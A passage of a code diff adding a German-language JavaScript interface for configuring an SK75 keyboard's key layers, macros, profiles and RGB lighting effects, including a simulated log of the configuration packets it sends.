+  const s = document.createElementNS(NS, "svg"), b = Math.max(...zeilen.map((z) => z.length));
+  s.setAttribute("class", "pix"); s.setAttribute("width", b * g); s.setAttribute("height", zeilen.length * g);
+  s.setAttribute("viewBox", `0 0 ${b} ${zeilen.length}`); s.setAttribute("aria-hidden", "true");
+  const d = {};
+  zeilen.forEach((z, y) => [...z].forEach((c, x) => { if (c !== "." && c !== " ") d[c] = (d[c] || "") + `M${x} ${y}h1v1h-1z`; }));
+  for (const [c, p] of Object.entries(d)) { const e = document.createElementNS(NS, "path"); e.setAttribute("d", p); e.setAttribute("fill", PFARBE[c]); s.append(e); }
+  return s;
+}
+const HIRTE = {
+  steht: ["..kk..........", ".k..k...hhh...", "....k..hhhhh..", "....k.HHHHHHH.", "...k....sss...", "...k....sss...", "...k...cccC...", "...k..ccccCC..", "...ksscccccCC.", "...k..ccccCCC.", "...k..ccccCCC.", "...k..cccccCC.", "...k.ccccccCCC", "...k.ccccccCCC", "...k..dd..dd..", "...k..DD..DD.."],
+  treibt: [".............kk.", "...hhh......k..k", "..hhhhh....k....", ".HHHHHHH..k.....", "...sss...k......", "...sss..k.......", "..cccCsk........", ".ccccsks........", ".cccccCC........", ".ccccCCC........", ".ccccCCC........", ".cccccCC........", "ccccccCCC.......", "ccccccCCC.......", "..dd..dd........", "..DD...DD......."],
+  haelt: ["..kk........s.", ".k..k...hhh.s.", "....k..hhhhhs.", "....k.HHHHHHc.", "...k....sss.c.", "...k....sss.c.", "...k...cccCcc.", "...k..ccccCC..", "...ksscccccC..", "...k..ccccCC..", "...k..ccccCCC.", "...k..cccccCC.", "...k.ccccccCCC", "...k.ccccccCCC", "...k..dd..dd..", "...k..DD..DD.."],
+  sitzt: ["..............", "..............", "..............", "......hhh.....", ".....hhhhh....", "....HHHHHHH...", "......sss.....", "......sss.....", ".....cccCC....", "....ccccCCC...", "....ccccCCC...", "....cccssCC...", "...ccccccCCC..", "...ddcccccdd..", ".k............", "k..kkkkkkkkkkk"],
+};
+const SCHAF = ["..wwwwww......", ".wwwwwwwwDD...", "wwwwwwwwwDDD..", "wwmmwwwwwDDDD.", "wwmmwwwwwwDD..", "WwwwwwwwwW....", ".WWWWWWWW.....", "..D.D..D.D....", "..D.D..D.D...."];
+const GATTER = {
+  zu: ["zz............zz", "zz............zz", "zzZZZZZZZZZZZZzz", "zz.Z........Z.zz", "zz..Z......Z..zz", "zzZZZZZZZZZZZZzz", "zz....Z..Z....zz", "zz.....ZZ.....zz", "zz....Z..Z....zz", "zzZZZZZZZZZZZZzz", "zz..Z......Z..zz", "zz.Z........Z.zz", "zzZZZZZZZZZZZZzz", "zz............zz", "zz............zz"],
+  auf: ["zz............zz", "zz............zz", "zzZ...........zz", "zzZZ..........zz", "zzZ.Z.........zz", "zzZZZ.........zz", "zzZZZ.........zz", "zzZ.Z.........zz", "zzZZZ.........zz", "zzZZZ.........zz", "zzZ.Z.........zz", "zzZZ..........zz", "zzZ...........zz", "zz............zz", "zz............zz"],
+};
+
+/* ---------- Tastatur: 82 Positionen in der Reihenfolge der Firmware ---------- */
+const T = []; // {x,y,w,h,code,hid,l,s}
+(function () {
+  const r = (y, x, liste) => liste.forEach((t) => { const [l, code, hid, w = 1, s, gap = 0, hh = 1] = t; x += gap; T.push({ x: +x.toFixed(2), y, w, h: hh, l, code, hid, s }); x += w; });
+  const f = (n, gap) => ["F" + n, "F" + n, 0x39 + n, 1, null, gap];
+  r(0, 0, [["Esc", "Escape", 0x29], f(1, .3), f(2), f(3), f(4), f(5, .3), f(6), f(7), f(8), f(9, .2), f(10), f(11), f(12), ["Entf", "Delete", 0x4c, 1, null, .2], ["Pos1", "Home", 0x4a]]);
+  r(1.1, 0, [["^", "Backquote", 0x35, 1, "°"], ...[..."1234567890"].map((c, i) => [c, "Digit" + c, 0x1e + i, 1, "!\"§$%&/()="[i]]), ["ß", "Minus", 0x2d, 1, "?"], ["´", "Equal", 0x2e, 1, "`"], ["Rück", "Backspace", 0x2a, 2], ["Ende", "End", 0x4d]]);
+  const bu = (s) => [...s].map((c) => { const p = { Z: "Y", Y: "Z", "Ü": "BracketLeft", "Ö": "Semicolon", "Ä": "Quote" }[c] || c; return [c, p.length > 1 ? p : "Key" + p, { "Ü": 0x2f, "Ö": 0x33, "Ä": 0x34 }[c] || 4 + p.charCodeAt(0) - 65]; });
+  r(2.1, 0, [["Tab", "Tab", 0x2b, 1.65], ...bu("QWERTZUIOPÜ"), ["+", "BracketRight", 0x30, 1, "*"], ["Enter", "Enter", 0x28, 1.35, null, 0, 2]]);
+  r(3.1, 0, [["Feststell", "CapsLock", 0x39, 1.85], ...bu("ASDFGHJKLÖÄ"), ["#", "Backslash", 0x32, 1, "'"]]);
+  r(2.1, 15, [["Bild ↑", "PageUp", 0x4b]]); r(3.1, 15, [["Bild ↓", "PageDown", 0x4e]]);
+  r(4.1, 0, [["Shift", "ShiftLeft", 0xe1, 1.25], ["<", "IntlBackslash", 0x64, 1, ">"], ...bu("YXCVBNM"), [",", "Comma", 0x36, 1, ";"], [".", "Period", 0x37, 1, ":"], ["-", "Slash", 0x38, 1, "_"], ["Shift R", "ShiftRight", 0xe5, 1.75], ["↑", "ArrowUp", 0x52]]);
+  r(5.1, 0, [["Strg", "ControlLeft", 0xe0, 1.3], ["Win", "MetaLeft", 0xe3, 1.3], ["Alt", "AltLeft", 0xe2, 1.3], ["Leertaste", "Space", 0x2c, 6.2], ["AltGr", "AltRight", 0xe6, 1.3], ["Fn", "", 0, 1.3], ["←", "ArrowLeft", 0x50, 1, null, .3], ["↓", "ArrowDown", 0x51], ["→", "ArrowRight", 0x4f]]);
+})();
+const POS = new Map(T.map((t, i) => [t.l, i]));
+const CODE = new Map(T.map((t, i) => [t.code, i]));
+const pos = (...n) => n.map((x) => POS.get(x));
+const GRUPPEN = { WASD: pos("W", "A", "S", "D"), Pfeile: pos("↑", "←", "↓", "→"), "F-Reihe": T.map((t, i) => i).filter((i) => /^F\d/.test(T[i].l)), Zahlen: pos(..."1234567890"), Umschalter: pos("Shift", "Strg", "Win", "Alt", "Shift R", "AltGr", "Fn"), Alle: T.map((_, i) => i) };
+
+/* Belegung: {l Beschriftung, s Zweitzeichen, t ausgeschrieben, b Verhalten, p Parameter} */
+const kp = (l, hid, s, t) => ({ l, s, t: t || l, b: 3, p: hid ? 0x70000 + hid : 0 });
+const son = (l, t, b, p = 0) => ({ l, t, b, p });
+const DURCH = { l: "", t: "durchlässig", durch: true, b: 1, p: 0 };
+const ebenen = [{ n: "Basis" }, { n: "Fn" }, { n: "frei" }, { n: "frei" }];
+const BASIS = T.map((t) => (t.l === "Fn" ? son("Fn", "Ebene 2, solange gehalten", 6, 1) : kp(t.l, t.hid, t.s)));
+const FN = T.map(() => DURCH);
+const MEDIEN = [son("Zurück", "voriger Titel", 3, 0xc00b6), son("Weiter", "nächster Titel", 3, 0xc00b5), son("Play", "Wiedergabe / Pause", 3, 0xc00cd), son("Stumm", "Ton aus", 3, 0xc00e2), son("Leiser", "Ton leiser", 3, 0xc00ea), son("Lauter", "Ton lauter", 3, 0xc00e9), son("Dunkler", "Bildschirm dunkler", 3, 0xc0070), son("Heller", "Bildschirm heller", 3, 0xc006f)];
+const FUNK = [son("BT 1", "Bluetooth Platz 1", 12, 0), son("BT 2", "Bluetooth Platz 2", 12, 1), son("BT 3", "Bluetooth Platz 3", 12, 2), son("2,4 G", "2,4-GHz-Stick", 13), son("USB BT", "USB / Bluetooth wechseln", 14, 0), son("BT neu", "Kopplung löschen", 15, 0), son("Studio", "Bearbeiten freigeben", 16)];
+const LICHTB = [son("Licht", "Licht an / aus", 17, 0), son("Effekt", "nächster Effekt", 17, 1), son("Farbe", "nächste Farbe", 17, 2), son("Akku", "Akkustand zeigen", 17, 9), son("Licht +", "Licht heller", 17, 3), son("Licht −", "Licht dunkler", 17, 4), son("Tempo +", "Effekt schneller", 17, 5), son("Tempo −", "Effekt langsamer", 17, 6)];
+[["Esc", FUNK[6]], ["F1", FUNK[0]], ["F2", FUNK[1]], ["F3", FUNK[2]], ["F4", FUNK[3]], ["F5", MEDIEN[0]], ["F6", MEDIEN[1]], ["F7", MEDIEN[3]], ["F8", MEDIEN[4]], ["F9", MEDIEN[5]], ["F10", MEDIEN[2]], ["F11", MEDIEN[6]], ["F12", MEDIEN[7]], ["Entf", FUNK[5]], ["Pos1", FUNK[4]], ["Rück", LICHTB[0]], ["Enter", LICHTB[1]], ["#", LICHTB[2]], ["B", LICHTB[3]], ["↑", LICHTB[4]], ["↓", LICHTB[5]], ["→", LICHTB[6]], ["←", LICHTB[7]]].forEach(([k, b]) => (FN[POS.get(k)] = b));
+const karte = [BASIS, FN, T.map(() => DURCH), T.map(() => DURCH)];
+
+/* ---------- Zustand ---------- */
+const EFFEKTE = ["solid", "rainbow", "plasma", "twinkle", "comet", "aurora", "reactive", "ripple", "wave", "rain", "heatmap", "speedcolour"];
+const EFFEKTNAME = { solid: "Einfarbig", rainbow: "Regenbogen", plasma: "Plasma", twinkle: "Funkeln", comet: "Komet", aurora: "Nordlicht", reactive: "Anschlag", ripple: "Ringe", wave: "Welle", rain: "Regen", heatmap: "Wärme", speedcolour: "Tippfarbe" };
+const REAGIERT = new Set(["reactive", "ripple", "heatmap", "speedcolour"]);
+const Z = {
+  seite: 1, verbunden: true, entsperrt: true, ebene: 0, gewaehlt: new Set([POS.get("S")]), wartet: new Map(), undo: [], redo: [],
+  belegtab: "Zeichen", mods: new Set(), haltTeil: "getippt", schreibt: false, abbruch: null, bestaetigt: 0, gesichert: "18:31:07", test: null,
+  licht: { an: true, effekt: "wave", hue: 128, sat: 210, val: 200, speed: 48 }, lichtart: "effekt",
+  einzel: new Map(), einzelAn: false, rest: "dunkel", grund: "#2a1a4a", farbe: "#f7a3dc", lichtwahl: new Set(), lichtzeit: "18:42:10",
+  vorlagen: ["Zocken: WASD hell", "Vim-Tasten"], makro: 0, profil: 0, blick: null, profilfilter: "", viele: false,
+};
+const BEISPIEL = [[0, "AltGr", son("Fn", "Ebene 2, solange gehalten", 6, 1)], [0, "Fn", kp("Strg R", 0xe4, null, "Strg rechts")], [0, "Feststell", kp("Esc", 0x29)], [0, "F10", MEDIEN[2]], [0, "S", { l: "S", s: "Strg", t: "S, gehalten Strg", b: 7, p: 0xe0 }], [1, "S", kp("Strg S", 0x1000016, null, "Strg + S")], [1, "D", kp("Druck", 0x46)]];
+const setzeBeispiel = () => BEISPIEL.forEach(([e, t, b]) => Z.wartet.set(e + ":" + POS.get(t), b));
+const PROFILFARBEN = ["#5fd0c8", "#f7a3dc", "#e9b852", "#b9a2ff", "#9fd67a", "#f4ecdf"];
+const PROFILE = [
+  { n: "Alltag", f: 0, d: [], geaendert: true, l: { effekt: "wave", hue: 128 } },
+  { n: "Zocken", f: 1, d: [["Win", "aus"], ["Feststell", "Shift"], ["Q", "1"], ["E", "2"]], l: { effekt: "solid", hue: 238 }, einzel: "WASD" },
+  { n: "Java und IntelliJ", f: 2, d: [["Feststell", "Esc"], ["F5", "Strg+F5"], ["F8", "F8"], ["F9", "Strg+F2"], ["#", "{"], ["+", "}"]], l: { effekt: "solid", hue: 28 } },
+  { n: "Nacht", f: 3, d: [], l: { effekt: "solid", hue: 6, val: 40 } },
+  { n: "Mac am Schreibtisch", f: 5, d: [["Win", "Alt"], ["Alt", "Cmd"]], l: { effekt: "aurora", hue: 150 } },
+];
+const MEHRPROFILE = ["Berufsschule Mittwoch", "Präsentation Abschlussprojekt mit Folienfernbedienung auf der F-Reihe und gesperrter Win-Taste", "Excel", "Vim", "Vim mit Pfeilen auf HJKL", "Minecraft", "Blender", "Schnitt", "Discord stumm auf F10", "Nur Englisch (US-Zeichen)", "Vorlesung leise", "Besuch", "Zocken Kopie", "Zocken Kopie 2", "Test vom 12.12.", "Datenbankprojektdokumentationsvorlagen", "Musik", "Homeoffice", "Bewerbungen", "Git", "SQL", "Akku sparen", "Weihnachten", "Alles dunkel", "Fallback"]
+  .map((n, i) => ({ n, f: (i * 5 + 2) % 6, d: [["Feststell", "Esc"], ["F" + (1 + (i % 12)), "Weiter"], ["Pos1", "Play"]].slice(0, i % 4), l: { effekt: EFFEKTE[(i * 7) % 6], hue: (i * 41) % 255 } }));
+const profile = () => (Z.viele ? [...PROFILE, ...MEHRPROFILE] : PROFILE);
+const MAKROS = [
+  { n: "Grüße", t: "Fn + G", k: "G", s: [["text", "Viele Grüße"], ["taste", "Enter"], ["text", "Lucas"]] },
+  { n: "Zeile verdoppeln", t: "Fn + D", k: "D", s: [["runter", "Strg"], ["taste", "C"], ["hoch", "Strg"], ["pause", 40], ["taste", "Ende"], ["taste", "Enter"], ["runter", "Strg"], ["taste", "V"], ["hoch", "Strg"]] },
+  { n: "Hauptmethode in Java", t: "Fn + J", k: "J", s: [["text", "public static void main(String[] args) {"], ["taste", "Enter"], ["pause", 120], ["text", "}"], ["taste", "↑"]] },
+  { n: "Mikro stumm in Discord und Teams gleichzeitig umschalten", t: "F10", k: "F10", s: [["runter", "Strg"], ["runter", "Shift"], ["taste", "M"], ["hoch", "Shift"], ["hoch", "Strg"]] },
+];
+
+/* ---------- Uhr ---------- */
+let uhr0 = 18 * 3600 + 42 * 60 + 31, seit = performance.now(), versatz = null;
+const jetzt = () => (versatz != null ? versatz : uhr0 + (performance.now() - seit) / 1000);
+const zz = (n, l = 2) => String(n).padStart(l, "0");
+const zeit = (t = jetzt(), ms) => `${zz(Math.floor(t / 3600))}:${zz(Math.floor(t / 60) % 60)}:${zz(Math.floor(t) % 60)}` + (ms ? "," + zz(Math.floor((t % 1) * 1000), 3) : "");
+
+/* ---------- Pakete ---------- */
+const utf = (s) => [...new TextEncoder().encode(s)];
+function kopf(typ, n) { return n < 24 ? [typ << 5 | n] : n < 256 ? [typ << 5 | 24, n] : n < 65536 ? [typ << 5 | 25, n >> 8, n & 255] : [typ << 5 | 26, n >>> 24, (n >> 16) & 255, (n >> 8) & 255, n & 255]; }
+function cbor(v) {
+  if (v === true) return [0xf5]; if (v === false) return [0xf4]; if (v == null) return [0xf6];
+  if (typeof v === "number") return v < 0 ? kopf(1, -1 - v) : kopf(0, v);
+  if (typeof v === "string") { const b = utf(v); return [...kopf(3, b.length), ...b]; }
+  if (v instanceof Uint8Array) return [...kopf(2, v.length), ...v];
+  if (Array.isArray(v)) return [...kopf(4, v.length), ...v.flatMap(cbor)];
+  const e = Object.entries(v); return [...kopf(5, e.length), ...e.flatMap(([k, x]) => [...cbor(k), ...cbor(x)])];
+}
+const vint = (n) => { const o = []; do { let b = n % 128; n = Math.floor(n / 128); o.push(n ? b | 128 : b); } while (n); return o; };
+const pbv = (f, n) => [...vint(f << 3), ...vint(n)];
+const pbm = (f, b) => [...vint((f << 3) | 2), ...vint(b.length), ...b];
+const rahmen = (b) => [0xab, ...b.flatMap((x) => (x === 0xab || x === 0xac || x === 0xad ? [0xad, x] : [x])), 0xac];
+let folge = 0, frage = 0, logT = 0;
+const LOG = []; let logNr = 0, logPause = false;
+const text = (v) => JSON.stringify(v, (k, x) => (x instanceof Uint8Array ? `${x.length} Byte` : x)).replace(/"/g, "").replace(/([,:])/g, "$1 ");
+function eintrag(o) { logT = Math.max(jetzt(), logT) + (o.ein && o.ms ? o.ms / 1000 : 0); LOG.push({ nr: ++logNr, zeit: zeit(logT, true), ...o }); if (LOG.length > 600) LOG.shift(); planeLog(); }
+const DIENST = { 65: "Pixel 65", 67: "Werte 67" };
+const BEFEHL = { 65: ["set", "fill", "clear", "info"], 67: ["info", "list", "get", "set", "reset"] };
+const wechsel = (s) => { versatz = Math.max(jetzt(), logT) + s; };
+function smp(gruppe, id, schreiben, anfrage, antwort, ms, a = "licht") {
+  const seq = folge++ & 255;
+  for (const ein of [false, true]) {
+    if (ein && !antwort) break;
+    const inhalt = ein ? antwort : anfrage, last = cbor(inhalt), op = (schreiben ? 2 : 0) + (ein ? 1 : 0);
+    const bytes = [op, 0, last.length >> 8, last.length & 255, gruppe >> 8, gruppe & 255, seq, id, ...last];
+    
+    eintrag({ art: ein && antwort.rc ? "fehler" : a, ein, dienst: DIENST[gruppe], gruppe, befehl: BEFEHL[gruppe][id], inhalt: text(inhalt), ms: ein ? ms : null, bytes, was: "SMP-Paket, ohne Base64-Hülle der Konsole",
+      felder: [["Vorgang", ["lesen", "lesen, Antwort", "schreiben", "schreiben, Antwort"][op], 0, 1], ["Merker", "0", 1, 2], ["Länge", last.length + " Byte Inhalt", 2, 4], ["Gruppe", gruppe + (gruppe === 67 ? " · Einstellungen" : " · einzelne Tasten"), 4, 6], ["Folge", String(seq), 6, 7], ["Befehl", id + " · " + BEFEHL[gruppe][id], 7, 8], ["Inhalt (CBOR)", text(inhalt), 8, bytes.length]] });
+  }
+}
+function studio(befehl, inhalt, body, antwortText, antwortBody, ms, a = "tasten") {
+  const nr = ++frage;
+  for (const ein of [false, true]) {
+    if (ein && antwortBody == null) break;
+    const b = ein ? antwortBody : body, nutz = ein ? pbm(1, [...pbv(1, nr), ...b]) : [...pbv(1, nr), ...b], bytes = rahmen(nutz), kz = ein ? 2 + 1 + vint(nr).length : 1 + vint(nr).length;
+    
+    eintrag({ art: a, ein, dienst: "Studio", gruppe: "studio", befehl, inhalt: ein ? antwortText : inhalt, ms: ein ? ms : null, bytes, was: "Studio-Paket mit Rahmen",
+      felder: [["Anfang", "0xAB", 0, 1], ["Anfrage Nr.", String(nr), 1, 1 + kz], ["Befehl", befehl, 1 + kz, Math.min(bytes.length - 1, 3 + kz)], ["Inhalt", ein ? antwortText : inhalt, Math.min(bytes.length - 1, 3 + kz), bytes.length - 1], ["Ende", "0xAC", bytes.length - 1, bytes.length]] });
+  }
+}
+const ms = () => 8 + Math.round(Math.random() * 9);
+const setze = (k, v) => smp(67, 3, true, { k, v }, { rc: 0, v }, ms());
+function bindung(e, p, b) {
+  const wo = `${T[p].l} · Ebene ${e + 1}`;
+  studio("set_layer_binding", `${wo} = ${b.t}`, pbm(5, pbm(2, [...pbv(1, e), ...pbv(2, p), ...pbm(3, [...pbv(1, b.b * 2), ...pbv(2, b.p)])])), "OK", pbm(5, pbv(2, 0)), ms());
+  studio("get_keymap", "zurücklesen", pbm(5, pbv(1, 1)), `${wo} stimmt: ${b.t}`, pbm(5, pbm(1, pbm(1, [...pbv(1, e), ...pbm(3, [...pbv(1, b.b * 2), ...pbv(2, b.p)])]))), 38 + Math.round(Math.random() * 9));
+}
+function fehlerlog(t) { eintrag({ art: "fehler", ein: true, dienst: "Anschluss", gruppe: "", befehl: "getrennt", inhalt: t, ms: null, bytes: [], was: "", felder: [["Meldung", t, 0, 0]] }); }
+const geraet = [...pbm(1, utf("SK75 ISO")), ...pbm(2, [0x5a, 0x31, 0x0c, 0x77, 0xe2, 0x08])];
+function verlauf() {
+  versatz = 18 * 3600 + 42 * 60 + 7.214;
+  smp(67, 0, false, {}, { rc: 0, v: 1, n: 23, fx: EFFEKTE, rev: 4 }, 11, "verbindung"); wechsel(.02);
+  studio("get_device_info", "", pbm(3, pbv(1, 1)), "SK75 ISO", pbm(3, pbm(1, geraet)), 14, "verbindung"); wechsel(.01);
+  studio("get_lock_state", "", pbm(3, pbv(2, 1)), "gesperrt", pbm(3, pbv(2, 0)), 9, "verbindung"); wechsel(.02);
+  smp(67, 1, false, {}, { rc: 0, s: [["rgb.on", "b", null, null, 0], ["rgb.effect", "e", EFFEKTE, null, 0], ["rgb.hue", "u", 0, 255, 0]], next: 3 }, 17, "verbindung"); wechsel(.02);
+  smp(67, 2, false, {}, { rc: 0, v: { "rgb.on": true, "rgb.effect": "wave", "rgb.hue": 128, "rgb.sat": 210, "rgb.val": 200, "rgb.speed": 48 }, next: 6 }, 16); wechsel(.01);
+  smp(67, 2, false, { i: 6 }, { rc: 0, v: { "rgb.boot_effect": "last", "rgb.idle_s": 300, "rgb.idle_mode": "dim", "ind.caps_style": "key", "ind.caps_color": 0xffffff } }, 15); wechsel(2.31);
+  if (!Z.entsperrt) { versatz = null; return; }
+  frage += 0; studio("lock_state_changed", "", pbm(3, pbv(2, 1)), "entsperrt", pbm(3, pbv(1, 1)), 0, "verbindung"); wechsel(.02);
+  studio("get_keymap", "", pbm(5, pbv(1, 1)), "4 Ebenen, 82 Tasten je Ebene", pbm(5, pbm(1, pbm(1, [...pbv(1, 0), ...pbm(2, utf("Base"))]))), 46); wechsel(.02);
+  studio("check_unsaved_changes", "", pbm(5, pbv(3, 1)), "nein", pbm(5, pbv(3, 0)), 9); wechsel(12.4);
+  setze("rgb.speed", 48); wechsel(.4); setze("rgb.hue", 128);
+  versatz = null;
+}
+
+/* ---------- Licht berechnen ---------- */
+function hsv(hh, s, v) { hh = (((hh % 256) + 256) % 256) / 256 * 6; s /= 255; const i = Math.floor(hh), f = hh - i, p = v * (1 - s), q = v * (1 - s * f), t = v * (1 - s * (1 - f)); return [[v, t, p], [q, v, p], [p, v, t], [p, q, v], [t, p, v], [v, p, q]][i % 6]; }
+const druecke = new Map(); let tippe = 0;
+function effektfarbe(e, i, t, L) {
+  const k = T[i], cx = k.x + k.w / 2, cy = k.y + .5, p = t * (1 / 34 + (L.speed / 255) * (1 / 1.7 - 1 / 34)), v = L.val, z = Math.sin(i * 12.9898) * 43758.5453, zuf = z - Math.floor(z);
+  const seit = druecke.has(i) ? t - druecke.get(i) : 99;
+  switch (e) {
+    case "rainbow": return hsv(cx * 16 - p * 256, L.sat, v);
+    case "plasma": return hsv(L.hue + 60 * (Math.sin(cx * .7 + p * 6) + Math.sin(cy * 1.1 - p * 5) + Math.sin((cx + cy) * .4 + p * 4)), L.sat, v);
+    case "twinkle": return hsv(L.hue + zuf * 26, L.sat * (.5 + zuf / 2), v * (.12 + .88 * Math.max(0, Math.sin(p * 9 + zuf * 40)) ** 3));
+    case "comet": { const d = ((p * 24 - cx + cy) % 24 + 24) % 24; return hsv(L.hue + d * 5, L.sat, v * Math.max(.05, 1 - d / 8)); }
+    case "aurora": return hsv(L.hue + 34 * Math.sin(cx * .45 + p * 5), L.sat, v * (.45 + .55 * Math.sin(cx * .5 - p * 6 + cy * .5) ** 2));
+    case "wave": return hsv(L.hue + 30 * Math.sin((cx + cy * 1.4) * .38 - p * 6.3), L.sat, v * (.72 + .28 * Math.sin((cx + cy * 1.4) * .38 - p * 6.3)));
+    case "rain": { const d = ((p * 14 - cy + zuf * .1 + Math.sin(Math.round(cx) * 78.2) * 9) % 9 + 9) % 9; return hsv(L.hue, L.sat, v * Math.max(.06, 1 - d / 4)); }
+    case "reactive": { let m = 9; druecke.forEach((x) => (m = Math.min(m, t - x))); return hsv(L.hue, L.sat, v * Math.max(.2, 1 - m * 1.6)); }
+    case "ripple": { let b = .1; druecke.forEach((x, j) => { const a = t - x, r = Math.hypot(cx - T[j].x - T[j].w / 2, cy - T[j].y - .5); if (a < 1.6) b = Math.max(b, 1 - Math.abs(r - a * 9) * .7); }); return hsv(cx * 14 + t * 30, L.sat, v * b); }
+    case "heatmap": return hsv(170 - 170 * Math.max(0, 1 - seit / 6), L.sat, v * (.25 + .75 * Math.max(0, 1 - seit / 6)));
+    case "speedcolour": return hsv(L.hue, L.sat * Math.min(1, .25 + tippe), v * Math.min(1, .25 + tippe));
+    default: return hsv(L.hue, L.sat, v);
+  }
+}
+const rgb = (a) => `rgb(${a.map((x) => Math.round(x)).join(" ")})`;
+const hexrgb = (f) => [1, 3, 5].map((i) => parseInt(f.slice(i, i + 2), 16));
+
+/* ---------- Bretter ---------- */
+const bretter = {}; // seite → {el, tasten[], unten}
+function beschrifte(el, l, s, lang) {
+  const teil = (x) => { const m = /^(Bild )?([↑↓←→])$/.exec(x || ""); if (!m) return x; return [m[1] ? "Bild" : null, ico({ "↑": "hoch", "↓": "runter", "←": "links", "→": "rechts" }[m[2]])]; };
+  el.replaceChildren(...[s && s.length === 1 ? h("small", {}, s) : null, h("b", {}, teil(l)), s && s.length > 1 ? h("small", {}, s) : null].filter(Boolean));
+}
+function brett(name, klick) {
+  const tasten = T.map((t, i) => h("button", { class: "taste" + (t.l === "Enter" ? " enter" : ""), style: `--x:${t.x};--y:${t.y};--w:${t.w};--h:${t.h}`, "data-i": i, tabindex: i ? -1 : 0, type: "button" }, h("span", { class: "licht" }), h("span", { class: "kappe" })));
+  const el = h("div", { class: "brett", role: "group", "aria-label": "Tastatur" }, tasten), unten = h("div", { class: "unten" });
+  bretter[name] = { el, tasten, unten, alt: [] };
+  if (klick) lasso(el, tasten, klick);
+  el.addEventListener("keydown", (e) => {
+    const i = +document.activeElement?.dataset?.i, r = { ArrowLeft: [-1, 0], ArrowRight: [1, 0], ArrowUp: [0, -1], ArrowDown: [0, 1] }[e.key];
+    if (!r || Z.test || Number.isNaN(i)) return; e.preventDefault();
+    const m = (t) => [t.x + t.w / 2, t.y + t.h / 2], [x, y] = m(T[i]); let best = -1, wert = 99;
+    T.forEach((t, j) => { const [a, b] = m(t), dx = a - x, dy = b - y, vorn = r[0] ? dx * r[0] : dy * r[1], quer = Math.abs(r[0] ? dy : dx); if (j !== i && vorn > .3 && vorn + quer * 2.4 < wert) { wert = vorn + quer * 2.4; best = j; } });
+    if (best >= 0) { tasten[i].tabIndex = -1; tasten[best].tabIndex = 0; tasten[best].focus(); }
+  });
+  return h("div", { class: "gehaeuse" }, h("div", { class: "innen" }, el, unten));
+}
+let zieht = false;
+function lasso(el, tasten, klick) {
+  let start, rahmen, geradeKlick = 0;
+  el.addEventListener("pointerdown", (e) => { if (e.button) return; const r = el.getBoundingClientRect(); start = { x: e.clientX - r.left, y: e.clientY - r.top, i: e.target.closest(".taste")?.dataset.i, dazu: e.shiftKey || e.ctrlKey || e.metaKey, id: e.pointerId }; });
+  el.addEventListener("pointermove", (e) => {
+    if (!start) return; const r = el.getBoundingClientRect(), x = e.clientX - r.left, y = e.clientY - r.top;
+    if (!rahmen && Math.hypot(x - start.x, y - start.y) > 8) { rahmen = h("div", { class: "lasso" }); el.append(rahmen); el.setPointerCapture(start.id); zieht = true; }
+    if (rahmen) rahmen.style.cssText = `left:${Math.min(x, start.x)}px;top:${Math.min(y, start.y)}px;width:${Math.abs(x - start.x)}px;height:${Math.abs(y - start.y)}px`;
+  });
+  const ende = (e) => {
+    if (!start) return;
+    if (rahmen) { const a = rahmen.getBoundingClientRect(); klick(tasten.map((t, i) => { const b = t.getBoundingClientRect(); return b.left < a.right && b.right > a.left && b.top < a.bottom && b.bottom > a.top ? i : -1; }).filter((i) => i >= 0), start.dazu); rahmen.remove(); geradeKlick = performance.now(); }
+    rahmen = null; start = null; setTimeout(() => (zieht = false), 0);
+  };
+  el.addEventListener("pointerup", ende); el.addEventListener("pointercancel", ende);
+  el.addEventListener("click", (e) => { const t = e.target.closest(".taste"); if (!t || performance.now() - geradeKlick < 60) return; klick([+t.dataset.i], e.shiftKey || e.ctrlKey || e.metaKey, true); });
+}
+const binding = (e, p) => Z.wartet.get(e + ":" + p) || karte[e][p];
+function maleBrett(name) {
+  const b = bretter[name]; if (!b) return;
+  const seite = name, gelesen = Z.verbunden && Z.entsperrt, e = seite === "tasten" ? Z.ebene : 0, vor = seite === "profile" && Z.blick != null ? new Map(profile()[Z.blick].d.map(([k, v]) => [POS.get(k), v])) : null;
+  b.el.closest(".gehaeuse").classList.toggle("wartend", !gelesen);
+  b.tasten.forEach((el, i) => {
+    let bind = !gelesen ? BASIS[i] : seite === "tasten" ? binding(e, i) : karte[e][i], l = bind.l, s = bind.s, cls = [], wort = "";
+    if (bind.durch) { const u = karte[0][i]; l = u.l; s = u.s && u.s.length === 1 ? null : u.s; cls.push("durch"); wort = "durchlässig, darunter " + u.t; }
+    if (seite === "tasten") {
+      if (gelesen && Z.wartet.has(e + ":" + i)) { cls.push("neu"); wort += " wartet"; }
+      if (Z.gewaehlt.has(i) && gelesen && !Z.test) { cls.push("gewaehlt"); wort += " gewählt"; }
+      if (Z.test?.has(i)) cls.push("geprueft"); if (Z.unten?.has(i)) cls.push("gedrueckt");
+      if (Z.abbruch && Z.abbruch.halt === e + ":" + i) { cls.push("halt"); wort += " hier brach es ab"; }
+    }
+    if (seite === "licht" && Z.lichtart === "einzel" && Z.lichtwahl.has(i)) cls.push("gewaehlt");
+    if (vor?.has(i)) { l = vor.get(i); s = null; cls.push("neu"); wort = "im Profil anders"; }
+    const mk = seite === "makros" ? MAKROS.findIndex((m) => POS.get(m.k) === i) : -1;
+    if (mk === Z.makro) cls.push("ausloeser");
+    if (l.length > 3 && T[i].w < 1.6) cls.push("lang");
+    const c = "taste" + (T[i].l === "Enter" ? " enter" : "") + " " + cls.join(" "); if (el.className !== c) el.className = c;
+    const sig = l + "|" + s; if (b.alt[i] !== sig) { b.alt[i] = sig; beschrifte(el.lastElementChild === el.children[1] ? el.children[1] : el.children[1], l, s); }
+    el.querySelector(".marke2")?.remove(); if (mk >= 0) el.append(h("span", { class: "marke2" }, "M" + (mk + 1)));
+    el.setAttribute("aria-label", `${T[i].l}: ${bind.durch || vor?.has(i) ? wort : bind.t + (wort ? "," + wort : "")}`);
+  });
+  const lt = !Z.verbunden ? "Licht: kein Stand" : vor ? EFFEKTNAME[profile()[Z.blick].l.effekt] + " · berechnet, Vorschau" : Z.einzelAn ? `${Z.einzel.size} einzelne Tasten · gesendet ${Z.lichtzeit}` : !Z.licht.an ? "Licht aus" : EFFEKTNAME[Z.licht.effekt] + (REAGIERT.has(Z.licht.effekt) ? " · berechnet, reagiert auf Tastendruck" : " · berechnet");
